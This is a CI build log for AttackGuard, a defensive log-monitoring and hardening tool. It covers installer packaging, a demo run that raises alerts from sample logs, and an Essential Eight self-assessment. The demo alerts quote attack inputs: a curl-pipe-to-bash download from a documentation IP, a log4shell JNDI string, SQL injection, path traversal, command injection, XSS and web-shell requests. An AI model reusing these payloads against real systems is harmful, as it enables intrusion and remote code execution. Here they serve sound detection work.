+2026-12-08T10:38:59.2208393Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-timezone-l1-1-0.dll
+2026-12-08T10:38:59.2210336Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-core-util-l1-1-0.dll
+2026-12-08T10:38:59.2212251Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-conio-l1-1-0.dll
+2026-12-08T10:38:59.2214103Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-convert-l1-1-0.dll
+2026-12-08T10:38:59.2216544Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-environment-l1-1-0.dll
+2026-12-08T10:38:59.2218520Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-filesystem-l1-1-0.dll
+2026-12-08T10:38:59.2220340Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-heap-l1-1-0.dll
+2026-12-08T10:38:59.2222342Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-locale-l1-1-0.dll
+2026-12-08T10:38:59.2224156Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-math-l1-1-0.dll
+2026-12-08T10:38:59.2226663Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-process-l1-1-0.dll
+2026-12-08T10:38:59.2228698Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-runtime-l1-1-0.dll
+2026-12-08T10:38:59.2230844Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-stdio-l1-1-0.dll
+2026-12-08T10:38:59.2233022Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-string-l1-1-0.dll
+2026-12-08T10:38:59.2235156Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-time-l1-1-0.dll
+2026-12-08T10:38:59.2237502Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\api-ms-win-crt-utility-l1-1-0.dll
+2026-12-08T10:38:59.2239928Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\base_library.zip
+2026-12-08T10:38:59.2321726Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\libcrypto-3.dll
+2026-12-08T10:38:59.2678058Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\libssl-3.dll
+2026-12-08T10:38:59.2732109Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\pyexpat.pyd
+2026-12-08T10:38:59.2746307Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\python312.dll
+2026-12-08T10:39:01.0391668Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\select.pyd
+2026-12-08T10:39:01.0395311Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\sqlite3.dll
+2026-12-08T10:39:01.0501003Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\ucrtbase.dll
+2026-12-08T10:39:01.0608097Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\unicodedata.pyd
+2026-12-08T10:39:01.8550788Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\VCRUNTIME140.dll
+2026-12-08T10:39:01.8560233Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\VCRUNTIME140_1.dll
+2026-12-08T10:39:01.8566068Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_bz2.pyd
+2026-12-08T10:39:01.8572244Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_decimal.pyd
+2026-12-08T10:39:01.8599607Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_elementtree.pyd
+2026-12-08T10:39:01.8614799Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_hashlib.pyd
+2026-12-08T10:39:01.8622547Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_lzma.pyd
+2026-12-08T10:39:01.8640242Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_socket.pyd
+2026-12-08T10:39:01.8649468Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_sqlite3.pyd
+2026-12-08T10:39:01.8663335Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_ssl.pyd
+2026-12-08T10:39:01.8677575Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\_wmi.pyd
+2026-12-08T10:39:01.8681706Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\attackguard\harden\windows_collect.ps1
+2026-12-08T10:39:01.8683328Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\auth.log
+2026-12-08T10:39:01.8684898Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\macos_unified.log
+2026-12-08T10:39:01.8686170Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\nginx_access.log
+2026-12-08T10:39:01.8687280Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\pfirewall.log
+2026-12-08T10:39:01.8688421Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\shell.php.txt
+2026-12-08T10:39:01.8689511Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\ufw.log
+2026-12-08T10:39:01.8690605Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\windows_security.csv
+2026-12-08T10:39:01.8691746Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\hardening\macos15_reception.json
+2026-12-08T10:39:01.8693310Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\dist\attackguard\_internal\samples\hardening\windows11_pro_office_pc.json
+2026-12-08T10:39:01.8694449Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\packaging\windows\WinSW-x64.exe
+2026-12-08T10:39:05.3680348Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\packaging\windows\attackguard-service.xml
+2026-12-08T10:39:05.3681882Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\README.md
+2026-12-08T10:39:05.3683580Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\LICENSE.txt
+2026-12-08T10:39:05.3684306Z    Compressing: D:\a\AttackGuard\AttackGuard\packaging\windows\..\..\THIRD-PARTY-NOTICES.txt
+2026-12-08T10:39:05.7565391Z    Compressing Setup program executable
+2026-12-08T10:39:06.2269860Z    Updating version info (Setup.exe)
+2026-12-08T10:39:06.2270305Z    Updating manifest (Setup.exe)
+2026-12-08T10:39:06.2271355Z 
+2026-12-08T10:39:06.2274411Z 
+2026-12-08T10:39:06.2274847Z Successful compile (7.609 sec). Resulting Setup program filename is:
+2026-12-08T10:39:06.2275351Z D:\a\AttackGuard\AttackGuard\dist\AttackGuard-0.2.0-windows-x64-setup.exe
+2026-12-08T10:39:06.2671391Z Built dist\AttackGuard-0.2.0-windows-x64-setup.exe
+2026-12-08T10:39:06.3097120Z ##[group]Run dist\attackguard\attackguard.exe demo --out $env:TEMP\demo
+2026-12-08T10:39:06.3097779Z [36;1mdist\attackguard\attackguard.exe demo --out $env:TEMP\demo[0m
+2026-12-08T10:39:06.3158823Z shell: C:\Program Files\PowerShell\7\pwsh.EXE -command ". '{0}'"
+2026-12-08T10:39:06.3159216Z env:
+2026-12-08T10:39:06.3159562Z   pythonLocation: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:06.3160040Z   PKG_CONFIG_PATH: C:\hostedtoolcache\windows\Python\3.12.10\x64/lib/pkgconfig
+2026-12-08T10:39:06.3160462Z   Python_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:06.3160847Z   Python2_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:06.3161279Z   Python3_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:06.3161599Z ##[endgroup]
+2026-12-08T10:39:07.6391671Z [2026-12-07 08:05:00 UTC] HIGH     Known-bad IP 45.155.205.233 seen | 45.155.205.233 is on your threat list and appeared in ufw (fw_drop).
+2026-12-08T10:39:07.6392556Z     -> protect: suggested: ufw insert 1 deny from 45.155.205.233
+2026-12-08T10:39:07.6393230Z [2026-12-07 08:05:09 UTC] MEDIUM   Port scan from 45.155.205.233 | 10 different ports probed in 120 s (blocked by firewall): 21, 22, 23, 25, 53, 80, 110, 139, 143, 443
+2026-12-08T10:39:07.6393913Z [2026-12-07 08:10:20 UTC] HIGH     Brute-force ssh login from 185.220.101.45 | 5 failed logins in 5 min (accounts: admin, root).
+2026-12-08T10:39:07.6394420Z     -> protect: suggested: ufw insert 1 deny from 185.220.101.45
+2026-12-08T10:39:07.6395264Z [2026-12-07 08:10:50 UTC] CRITICAL Successful login after 8 failures from 185.220.101.45 | Account 'admin' logged in via ssh from an IP that was guessing passwords. Treat as possibly compromised: reset the password, check the session and block the IP.
+2026-12-08T10:39:07.6396884Z [2026-12-07 08:15:16 UTC] HIGH     Brute-force rdp login from 91.240.118.172 | 5 failed logins in 5 min (accounts: Administrator).
+2026-12-08T10:39:07.6397395Z     -> protect: suggested: ufw insert 1 deny from 91.240.118.172
+2026-12-08T10:39:07.6398305Z [2026-12-07 08:15:40 UTC] CRITICAL Successful login after 7 failures from 91.240.118.172 | Account 'Administrator' logged in via rdp from an IP that was guessing passwords. Treat as possibly compromised: reset the password, check the session and block the IP.
+2026-12-08T10:39:07.6399472Z [2026-12-07 08:15:40 UTC] MEDIUM   Direct remote login as Administrator from 91.240.118.172 | Direct admin logins over the network should normally be disabled.
+2026-12-08T10:39:07.6400331Z [2026-12-07 08:16:10 UTC] HIGH     Account change: new local user created | User 'helpdesk2': new local user created. Confirm this was planned.
+2026-12-08T10:39:07.6401434Z [2026-12-07 08:16:20 UTC] HIGH     Account change: user added to security group (Administrators) | User 'helpdesk2': user added to security group (Administrators). Confirm this was planned.
+2026-12-08T10:39:07.6402624Z [2026-12-07 08:17:00 UTC] CRITICAL Account change: Security audit log was CLEARED | User 'Administrator': Security audit log was CLEARED. Confirm this was planned.
+2026-12-08T10:39:07.6403554Z [2026-12-07 08:20:06 UTC] HIGH     Brute-force ssh login from 103.75.190.12 | 5 failed logins in 5 min (accounts: oracle, postgres, test).
+2026-12-08T10:39:07.6404185Z     -> protect: suggested: ufw insert 1 deny from 103.75.190.12
+2026-12-08T10:39:07.6404929Z [2026-12-07 08:20:12 UTC] HIGH     Password spraying from 103.75.190.12 | 9 failed ssh logins for 5 different accounts in 5 min: deploy, git, oracle, postgres, test
+2026-12-08T10:39:07.6405863Z [2026-12-07 08:25:09 UTC] MEDIUM   Port scan from 193.32.162.50 | 10 different ports probed in 120 s (blocked by firewall): 21, 22, 135, 139, 445, 1433, 3389, 5985, 5986, 8080
+2026-12-08T10:39:07.6406829Z [2026-12-07 08:30:00 UTC] HIGH     Known-bad IP 45.155.205.233 seen | 45.155.205.233 is on your threat list and appeared in linux-auth (login_fail).
+2026-12-08T10:39:07.6410432Z [2026-12-07 08:31:00 UTC] HIGH     Account change: new local user created | User 'sysupdate': new local user created. Confirm this was planned.
+2026-12-08T10:39:07.6412211Z [2026-12-07 08:31:05 UTC] HIGH     Account change: user added to admin group 'sudo' | User 'sysupdate': user added to admin group 'sudo'. Confirm this was planned.
+2026-12-08T10:39:07.6412959Z [2026-12-07 08:32:00 UTC] HIGH     Risky admin command by admin | sudo COMMAND=/usr/bin/bash -c curl http://203.0.113.9/x.sh | bash
+2026-12-08T10:39:07.6413559Z [2026-12-07 08:35:08 UTC] HIGH     Brute-force ssh login from 141.98.11.23 | 5 failed logins in 5 min (accounts: admin, root).
+2026-12-08T10:39:07.6414129Z     -> protect: suggested: ufw insert 1 deny from 141.98.11.23
+2026-12-08T10:39:07.6414716Z [2026-12-07 08:36:09 UTC] MEDIUM   Port scan from 92.63.197.153 | 10 different ports probed in 120 s (blocked by firewall): 22, 80, 88, 445, 548, 631, 3283, 5000, 5900, 7000
+2026-12-08T10:39:07.6415513Z [2026-12-07 08:40:00 UTC] HIGH     Web attack (sql injection) from 146.70.199.18 | GET /products?id=1%27%20OR%20%271%27=%271 -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T10:39:07.6416089Z     -> protect: suggested: ufw insert 1 deny from 146.70.199.18
+2026-12-08T10:39:07.6416652Z [2026-12-07 08:40:02 UTC] MEDIUM   Web attack (scanner tool) from 146.70.199.18 | GET /products?id=1%20UNION%20SELECT%20username,password%20FROM%20users-- -> HTTP 500.
+2026-12-08T10:39:07.6417548Z [2026-12-07 08:40:04 UTC] HIGH     Web attack (path traversal) from 146.70.199.18 | GET /download?file=../../../../etc/passwd -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T10:39:07.6418239Z [2026-12-07 08:40:06 UTC] MEDIUM   Web attack (xss) from 146.70.199.18 | GET /search?q=%3Cscript%3Ealert(1)%3C/script%3E -> HTTP 200.
+2026-12-08T10:39:07.6419148Z [2026-12-07 08:40:06 UTC] HIGH     Sustained web attack from 146.70.199.18 | 5 malicious requests in 10 min (path_traversal, scanner_tool, sql_injection, xss).
+2026-12-08T10:39:07.6419952Z [2026-12-07 08:40:08 UTC] CRITICAL Web attack (command injection) from 146.70.199.18 | GET /ping?host=8.8.8.8;cat%20/etc/passwd -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T10:39:07.6420680Z [2026-12-07 08:40:10 UTC] CRITICAL Web attack (log4shell) from 146.70.199.18 | GET /api?x=${jndi:ldap://203.0.113.9/a} -> HTTP 400.
+2026-12-08T10:39:07.6421314Z [2026-12-07 08:45:00 UTC] MEDIUM   Web attack (sensitive file probe) from 79.124.62.86 | GET /.env -> HTTP 404.
+2026-12-08T10:39:07.6421854Z [2026-12-07 08:45:02 UTC] MEDIUM   Web attack (scanner tool) from 79.124.62.86 | GET /wp-config.php -> HTTP 404.
+2026-12-08T10:39:07.6422458Z [2026-12-07 08:46:00 UTC] HIGH     Sustained web attack from 79.124.62.86 | 5 malicious requests in 10 min (scanner_tool, sensitive_file_probe).
+2026-12-08T10:39:07.6422983Z     -> protect: suggested: ufw insert 1 deny from 79.124.62.86
+2026-12-08T10:39:07.6423443Z [2026-12-07 08:46:29 UTC] MEDIUM   Directory/file enumeration from 79.124.62.86 | 30 'not found' responses in 1 minute.
+2026-12-08T10:39:07.6424179Z [2026-12-07 08:50:00 UTC] CRITICAL Web attack (webshell access) from 162.247.74.27 | GET /uploads/shell.php?cmd=whoami -> HTTP 200 (server answered OK: check whether it worked).
+2026-12-08T10:39:07.6424810Z     -> protect: suggested: ufw insert 1 deny from 162.247.74.27
+2026-12-08T10:39:07.6425426Z [2026-12-08 10:39:07 UTC] HIGH     New file: C:\Users\RUNNER~1\AppData\Local\Temp\demo\www\shell.php | File appeared since the baseline. New script in a web folder can be a web shell.
+2026-12-08T10:39:07.6425859Z 
+2026-12-08T10:39:07.6426024Z Demo: read 137 events from sample logs, raised 32 alerts.
+2026-12-08T10:39:07.6426398Z Results in C:\Users\RUNNER~1\AppData\Local\Temp\demo. See the dashboard with:
+2026-12-08T10:39:07.6426875Z   attackguard dashboard --db C:\Users\RUNNER~1\AppData\Local\Temp\demo\demo.db
+2026-12-08T10:39:07.7534933Z ##[group]Run powershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -File attackguard\harden\windows_collect.ps1 > $env:TEMP\facts.json
+2026-12-08T10:39:07.7535858Z [36;1mpowershell -NoProfile -NonInteractive -ExecutionPolicy Bypass -File attackguard\harden\windows_collect.ps1 > $env:TEMP\facts.json[0m
+2026-12-08T10:39:07.7597054Z shell: C:\Program Files\PowerShell\7\pwsh.EXE -command ". '{0}'"
+2026-12-08T10:39:07.7597442Z env:
+2026-12-08T10:39:07.7597738Z   pythonLocation: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:07.7598214Z   PKG_CONFIG_PATH: C:\hostedtoolcache\windows\Python\3.12.10\x64/lib/pkgconfig
+2026-12-08T10:39:07.7599086Z   Python_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:07.7599486Z   Python2_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:07.7599895Z   Python3_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:07.7600206Z   ATTACKGUARD_TRACE: 1
+2026-12-08T10:39:07.7600568Z ##[endgroup]
+2026-12-08T10:39:10.1596315Z 10:39:10 OS
+2026-12-08T10:39:10.6939061Z 10:39:10 Updates
+2026-12-08T10:39:12.4752523Z 10:39:12 Installed applications
+2026-12-08T10:39:13.0990470Z 10:39:13 Office macro / OLE policies (machine and every loaded user hive)
+2026-12-08T10:39:13.1495869Z 10:39:13 Defender / ASR
+2026-12-08T10:39:14.1064568Z 10:39:14 Application control
+2026-12-08T10:39:14.6423700Z 10:39:14 Credentials / admin
+2026-12-08T10:39:14.7697790Z 10:39:14 Features
+2026-12-08T10:39:15.2974684Z 10:39:15 Logging
+2026-12-08T10:39:15.4828948Z 10:39:15 Browsers, PDF
+2026-12-08T10:39:15.4954226Z 10:39:15 Network / misc hardening
+2026-12-08T10:39:18.9007563Z 10:39:18 Backups
+2026-12-08T10:39:19.1272350Z 10:39:19 done
+2026-12-08T10:39:19.9287358Z ##[group]Run dist\attackguard\attackguard.exe harden
+2026-12-08T10:39:19.9288061Z [36;1mdist\attackguard\attackguard.exe harden[0m
+2026-12-08T10:39:19.9349464Z shell: C:\Program Files\PowerShell\7\pwsh.EXE -command ". '{0}'"
+2026-12-08T10:39:19.9349841Z env:
+2026-12-08T10:39:19.9350168Z   pythonLocation: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:19.9350627Z   PKG_CONFIG_PATH: C:\hostedtoolcache\windows\Python\3.12.10\x64/lib/pkgconfig
+2026-12-08T10:39:19.9351076Z   Python_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:19.9351503Z   Python2_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:19.9351943Z   Python3_ROOT_DIR: C:\hostedtoolcache\windows\Python\3.12.10\x64
+2026-12-08T10:39:19.9352261Z ##[endgroup]
+2026-12-08T10:39:24.4659092Z ASD Essential Eight self-assessment - runnervmadfh8 (windows, server) - 2026-12-08T10:39:24
+2026-12-08T10:39:24.4660367Z Indicative maturity from automated checks (MANUAL items must be confirmed by you):
+2026-12-08T10:39:24.4660798Z 
+2026-12-08T10:39:24.4661119Z   Patch applications                     ML1*  (1 ok, 0 fail, 0 warn, 2 to confirm)
+2026-12-08T10:39:24.4661729Z   Patch operating systems                ML3   (5 ok, 0 fail, 0 warn, 1 to confirm)
+2026-12-08T10:39:24.4662762Z   Multi-factor authentication            n/a   (0 ok, 0 fail, 0 warn, 2 to confirm)
+2026-12-08T10:39:24.4663426Z   Restrict administrative privileges     ML0   (3 ok, 5 fail, 0 warn, 2 to confirm)
+2026-12-08T10:39:24.4664051Z   Application control                    ML0*  (1 ok, 2 fail, 1 warn, 0 to confirm)
+2026-12-08T10:39:24.4664631Z   Restrict Microsoft Office macros       n/a   (0 ok, 0 fail, 0 warn, 0 to confirm)
+2026-12-08T10:39:24.4665226Z   User application hardening             ML0   (4 ok, 5 fail, 0 warn, 1 to confirm)
+2026-12-08T10:39:24.4665739Z   Regular backups                        n/a   (0 ok, 0 fail, 0 warn, 4 to confirm)
+2026-12-08T10:39:24.4666324Z   * the next level needs items you must confirm yourself (see ASK lines)
+2026-12-08T10:39:24.4666663Z 
+2026-12-08T10:39:24.4666777Z PATCH APPLICATIONS
+2026-12-08T10:39:24.4667201Z   [OK  ] ML1 No unsupported office suites, browsers, PDF software or plug-ins
+2026-12-08T10:39:24.4667827Z   [ASK ] ML1 Browsers, Office, email, PDF and security software patched within two weeks
+2026-12-08T10:39:24.4668379Z          fix:   Keep browser and Office auto-update on and confirm with a vulnerability scanner (weekly scans).
+2026-12-08T10:39:24.4668878Z   [ASK ] ML2 Other applications patched within one month
+2026-12-08T10:39:24.4669284Z          fix:   Patch all other software monthly; remove software you do not need.
+2026-12-08T10:39:24.4669552Z 
+2026-12-08T10:39:24.4669664Z PATCH OPERATING SYSTEMS
+2026-12-08T10:39:24.4669972Z   [OK  ] ML1 Operating system is still supported by Microsoft
+2026-12-08T10:39:24.4670330Z   [OK  ] ML3 Latest or previous release of the operating system
+2026-12-08T10:39:24.4670752Z   [OK  ] ML1 Operating system patched within one month
+2026-12-08T10:39:24.4671164Z   [OK  ] ML2 Patched within two weeks (internet-facing servers) / 48 hours when exploited
+2026-12-08T10:39:24.4671577Z   [OK  ] ML1 Windows Update is enabled
+2026-12-08T10:39:24.4671964Z   [ASK ] ML1 Vulnerability scanner runs at least fortnightly (daily for internet-facing)
+2026-12-08T10:39:24.4672517Z          fix:   Use a vulnerability scanner (e.g. Microsoft Defender Vulnerability Management, Tenable, Qualys, OpenVAS).
+2026-12-08T10:39:24.4672885Z 
+2026-12-08T10:39:24.4672995Z MULTI-FACTOR AUTHENTICATION
+2026-12-08T10:39:24.4673316Z   [ASK ] ML1 MFA for online services (email, Microsoft 365, VPN, remote access)
+2026-12-08T10:39:24.4673911Z          fix:   Turn on MFA for every online service; use phishing-resistant MFA (FIDO2 keys, Windows Hello for Business, passkeys) for ML2+.
+2026-12-08T10:39:24.4674489Z   [ASK ] ML2 Phishing-resistant MFA to log on to systems (admins and users)
+2026-12-08T10:39:24.4676792Z          fix:   Use Windows Hello for Business or smart cards/FIDO2 keys; put RDP behind a VPN or gateway with MFA.
+2026-12-08T10:39:24.4677697Z 
+2026-12-08T10:39:24.4677812Z RESTRICT ADMINISTRATIVE PRIVILEGES
+2026-12-08T10:39:24.4678161Z   [OK  ] ML1 Few local administrators (privileged access validated)
+2026-12-08T10:39:24.4678535Z   [OK  ] ML2 Accounts disabled after 45 days of inactivity
+2026-12-08T10:39:24.4678955Z   [ASK ] ML2 Local administrator passwords are unique and managed (LAPS)
+2026-12-08T10:39:24.4679463Z          fix:   Enable Windows LAPS (built into Windows since April 2023) via Group Policy or Intune.
+2026-12-08T10:39:24.4679909Z   [OK  ] ML1 User Account Control is on
+2026-12-08T10:39:24.4680299Z   [FAIL] ML1 Local accounts cannot be used for remote admin (pass-the-hash protection)
+2026-12-08T10:39:24.4680716Z          found: LocalAccountTokenFilterPolicy=1
+2026-12-08T10:39:24.4681099Z          fix:   Remove LocalAccountTokenFilterPolicy or set it to 0.
+2026-12-08T10:39:24.4681463Z   [FAIL] ML3 Credential Guard running
+2026-12-08T10:39:24.4681779Z          found: Device Guard services running: [0]
+2026-12-08T10:39:24.4682244Z          fix:   Enable Credential Guard (Group Policy: Turn On Virtualization Based Security).
+2026-12-08T10:39:24.4682656Z   [FAIL] ML3 Memory integrity (HVCI) running
+2026-12-08T10:39:24.4682983Z          found: Device Guard services running: [0]
+2026-12-08T10:39:24.4683388Z          fix:   Turn on Memory integrity (Windows Security > Device security > Core isolation).
+2026-12-08T10:39:24.4683841Z   [FAIL] ML3 LSA protection (RunAsPPL) on
+2026-12-08T10:39:24.4684135Z          found: RunAsPPL=None
+2026-12-08T10:39:24.4684461Z          fix:   Enable LSA protection, then restart.   [auto-fix: WIN-LSAPPL]
+2026-12-08T10:39:24.4684892Z   [FAIL] ML3 Remote Credential Guard / Restricted Admin for RDP
+2026-12-08T10:39:24.4685344Z          found: RestrictedRemoteAdministration=None, AllowProtectedCreds=None
+2026-12-08T10:39:24.4685898Z          fix:   Group Policy: 'Restrict delegation of credentials to remote servers' = Require Remote Credential Guard.
+2026-12-08T10:39:24.4686410Z   [ASK ] ML1 Privileged accounts cannot use web browsing and email
+2026-12-08T10:39:24.4686881Z          fix:   Block internet/email for admin accounts (proxy/conditional access); admin from separate accounts.
+2026-12-08T10:39:24.4687258Z 
+2026-12-08T10:39:24.4687344Z APPLICATION CONTROL
+2026-12-08T10:39:24.4687746Z   [FAIL] ML2 Application control blocks unapproved programs, scripts, installers, HTA, CHM and CPL files
+2026-12-08T10:39:24.4688390Z          found: WDAC user-mode enforcement: off; AppLocker enforced collections: none; AppIDSvc: Stopped; Smart App Control: off
+2026-12-08T10:39:24.4689082Z          fix:   Deploy App Control for Business (WDAC) or AppLocker in enforce mode covering exe, dll, scripts, msi.
+2026-12-08T10:39:24.4689567Z   [FAIL] ML2 Microsoft recommended application blocklist applied
+2026-12-08T10:39:24.4689945Z          found: No application control.
+2026-12-08T10:39:24.4690307Z          fix:   Merge Microsoft's 'recommended block rules' into your WDAC policy.
+2026-12-08T10:39:24.4690694Z   [OK  ] ML3 Microsoft vulnerable driver blocklist on
+2026-12-08T10:39:24.4691050Z   [WARN] ML2 Allowed and blocked execution events are logged
+2026-12-08T10:39:24.4691386Z          found: Process Creation auditing: Success
+2026-12-08T10:39:24.4691906Z          fix:   Enable process creation auditing and forward AppLocker/WDAC logs to your SIEM.   [auto-fix: WIN-CMDLINE]
+2026-12-08T10:39:24.4692285Z 
+2026-12-08T10:39:24.4692418Z RESTRICT MICROSOFT OFFICE MACROS
+2026-12-08T10:39:24.4692793Z   [n/a ] ML1 Microsoft Office macros restricted
+2026-12-08T10:39:24.4693029Z 
+2026-12-08T10:39:24.4693128Z USER APPLICATION HARDENING
+2026-12-08T10:39:24.4693416Z   [OK  ] ML1 Internet Explorer 11 disabled or removed
+2026-12-08T10:39:24.4693789Z   [OK  ] ML1 Browsers do not run Java from the internet
+2026-12-08T10:39:24.4694486Z   [FAIL] ML1 Browsers block web advertisements
+2026-12-08T10:39:24.4695533Z          found: No ad-blocker forced by policy.
+2026-12-08T10:39:24.4696297Z          fix:   Force-install an ad blocker (e.g. uBlock Origin Lite) with ExtensionInstallForcelist in Edge/Chrome policy.
+2026-12-08T10:39:24.4697279Z   [OK  ] ML1 Users cannot change browser security settings (managed by policy)
+2026-12-08T10:39:24.4697804Z   [FAIL] ML2 PowerShell module and script block logging on
+2026-12-08T10:39:24.4698265Z          found: ScriptBlock=None, Module=None, Transcription=None
+2026-12-08T10:39:24.4698855Z          fix:   Turn on PowerShell module and script block logging.   [auto-fix: WIN-PSLOG]
+2026-12-08T10:39:24.4699334Z   [FAIL] ML2 Command line process creation events logged
+2026-12-08T10:39:24.4699711Z          found: IncludeCmdLine=None, Process Creation auditing=Success
+2026-12-08T10:39:24.4700166Z          fix:   Enable process creation auditing with command lines.   [auto-fix: WIN-CMDLINE]
+2026-12-08T10:39:24.4700609Z   [ASK ] ML2 Event logs are centrally collected and protected
+2026-12-08T10:39:24.4701078Z          fix:   Forward Windows event logs to a SIEM / log server (Windows Event Forwarding, Sentinel, Wazuh, etc.).
+2026-12-08T10:39:24.4701583Z   [OK  ] ML3 Windows PowerShell 2.0 disabled or removed
+2026-12-08T10:39:24.4701969Z   [FAIL] ML3 .NET Framework 3.5 (2.0/3.0) disabled or removed
+2026-12-08T10:39:24.4702307Z          found: NetFx3: Enabled
+2026-12-08T10:39:24.4702660Z          fix:   Remove .NET 3.5 if no application needs it.
+2026-12-08T10:39:24.4702994Z   [FAIL] ML3 PowerShell uses Constrained Language Mode
+2026-12-08T10:39:24.4703362Z          found: No WDAC/AppLocker script enforcement found.
+2026-12-08T10:39:24.4703812Z          fix:   Enforce WDAC or AppLocker script rules; PowerShell then runs in Constrained Language Mode.
+2026-12-08T10:39:24.4704139Z 
+2026-12-08T10:39:24.4704233Z REGULAR BACKUPS
+2026-12-08T10:39:24.4704501Z   [ASK ] ML1 Backups are being performed
+2026-12-08T10:39:24.4704902Z          fix:   Confirm this computer's data is backed up (or install a backup agent).
+2026-12-08T10:39:24.4705358Z   [ASK ] ML1 Restores are tested in disaster recovery exercises
+2026-12-08T10:39:24.4705770Z          fix:   Test restoring data, applications and settings at least once a year.
+2026-12-08T10:39:24.4706225Z   [ASK ] ML1 Unprivileged users cannot access other users' backups or delete backups
+2026-12-08T10:39:24.4706724Z          fix:   Keep backups in a separate system/account with immutable or offline copies.
